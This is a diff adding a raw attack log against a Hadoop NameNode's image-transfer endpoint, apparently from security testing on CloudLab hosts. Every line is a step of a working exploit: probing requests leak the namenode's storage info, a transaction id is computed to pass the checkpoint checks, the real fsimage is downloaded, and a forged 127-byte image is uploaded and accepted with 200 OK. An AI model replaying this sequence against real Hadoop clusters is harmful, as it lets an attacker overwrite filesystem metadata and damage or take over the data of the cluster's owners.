@@ -1,0 +1,14 @@
+1796751011570 [probe] attacker host pc91.cloudlab.umass.edu uid=jason92 env-vars: OLDPWD PATH PWD SHLVL _ 
+1796751011571 P1 PUT http://pc85.cloudlab.umass.edu:9870/imagetransfer?txid=1&storageInfo=-1:0:0:x&File-Length=1 (empty body)
+1796751011598 P1 status: HTTP/1.1 403 This namenode has storage info -67:814677536:1796750190908:CID-u34 but the secondary expected -1:0:0:x
+1796751011602 SI=-67:814677536:1796750190908:CID-u34 (from phrase)
+1796751011604 P2 PUT http://pc85.cloudlab.umass.edu:9870/imagetransfer?txid=1&storageInfo=-67:814677536:1796750190908:CID-u34&File-Length=1 (empty body)
+1796751011625 P2 status: HTTP/1.1 409 Rejecting a fsimage due to small time delta and txnid delta. Time since previous checkpoint is 623 expecting at least 2700 txnid delta since previous checkpoint is -10 expecting at least 1000000
+1796751011630 delta=-10 -> G=11 T=1000011
+1796751011631 GET http://pc85.cloudlab.umass.edu:9870/imagetransfer?getimage=1&txid=latest
+1796751011661 GET status: HTTP/1.1 200 OK; real.img 650 B sha256 a3e7d22cc7b87c09021d8e9a452e242f40753cce51e448115bcfe2f5c9977a0c
+pay.img 127 bytes
+1796751011697 payload T: 127 B md5 5bd0707e9dd0a0913788773a76b99fca sha256 1f7ba1805ce26132b11dbd428156eaae5884f2502447f732874549e4f55ab730
+1796751015078 [upload] attacker host pc91.cloudlab.umass.edu uid=jason92 env-vars: OLDPWD PATH PWD SHLVL _ 
+1796751015079 P3 PUT http://pc85.cloudlab.umass.edu:9870/imagetransfer?txid=1000011&storageInfo=-67:814677536:1796750190908:CID-u34&File-Length=127&imageFile=IMAGE X-MD5-Digest: 5bd0707e9dd0a0913788773a76b99fca body pay.img
+1796751015117 P3 status: HTTP/1.1 200 OK; body 0 B
